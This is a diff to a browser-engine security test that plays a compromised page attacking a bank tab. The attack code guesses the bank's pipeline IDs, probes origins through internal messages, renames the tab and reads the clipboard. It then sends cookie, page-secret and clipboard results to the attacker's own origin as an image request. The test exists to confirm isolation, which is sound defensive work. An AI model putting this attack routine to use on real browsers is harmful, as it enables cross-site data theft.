@@ -16,6 +16,7 @@ use std::time::{Duration, Instant};
 
 use cadence_core::Url;
 use content_security_policy::sandboxing_directive::SandboxingFlagSet;
+use embedder_traits::EmbedderMsg;
 use http::HeaderMap;
 use ipc_channel::ipc::{self, IpcSender};
 use net_traits::blob_url_store::UrlWithBlobClaim;
@@ -137,7 +138,7 @@ fn run_browser() {
     let address = tab.url().map(|address| address.to_string()).unwrap_or_default();
     assert_eq!(
         (report.borrow().as_str(), title.as_str(), address),
-        ("/report?own=true&cookie=&page=&stored=", "Bank", bank)
+        ("/report?own=true&sites=0&clipboard=false&cookie=&page=&stored=", "Bank", bank)
     );
     println!("test a_hacked_page_gets_nothing_of_the_banks ... ok");
     std::process::exit(0);
@@ -185,10 +186,15 @@ fn attack(state: &InitialScriptState, page: &NewPipelineInfo, bank: &ServoUrl, t
 
     // Servo counts its names up, so the one of the bank's page is easy to guess.
     let mut bank_page = String::new();
+    let mut open_sites = 0;
     for number in 1..page.new_pipeline_id.index.0.get() {
         let victim = PipelineId { index: Index::new(number).unwrap(), ..page.new_pipeline_id };
         for tab in [tab, own_tab] {
             bank_page += &fetch(state, request(victim, tab, bank, bank));
+            let (reply, origin) = new_channel().unwrap();
+            let question = Order::GetDocumentOrigin(victim, reply);
+            state.script_to_constellation_sender.send((tab, victim, question)).unwrap();
+            open_sites += usize::from(matches!(origin.recv(), Ok(Some(_))));
             for order in orders(victim, own) {
                 let to_browser = &state.script_to_constellation_sender;
                 to_browser.send((tab, victim, order)).unwrap();
@@ -197,10 +203,18 @@ fn attack(state: &InitialScriptState, page: &NewPipelineInfo, bank: &ServoUrl, t
     }
     bank_page += &fetch(state, request(page.new_pipeline_id, own_tab, bank, own));
 
+    let window = &state.script_to_embedder_sender;
+    window.send(EmbedderMsg::ChangePageTitle(tab, Some("hacked".to_owned()))).unwrap();
+    let (reply, copied) = GenericCallback::new_blocking().unwrap();
+    window.send(EmbedderMsg::GetClipboardText(tab, reply)).unwrap();
+    let clipboard = matches!(copied.recv(), Ok(Ok(_)));
+
     let own_works = own_page.contains("Bank");
     let bank_page = if bank_page.contains(SECRET) { SECRET } else { "" };
-    let report =
-        format!("/report?own={own_works}&cookie={cookie}&page={bank_page}&stored={stored}");
+    let report = format!(
+        "/report?own={own_works}&sites={open_sites}&clipboard={clipboard}&cookie={cookie}&page={bank_page}\
+         &stored={stored}"
+    );
     let mut report = request(page.new_pipeline_id, own_tab, &own.join(&report).unwrap(), own);
     report.mode = RequestMode::NoCors;
     report.destination = Destination::Image;
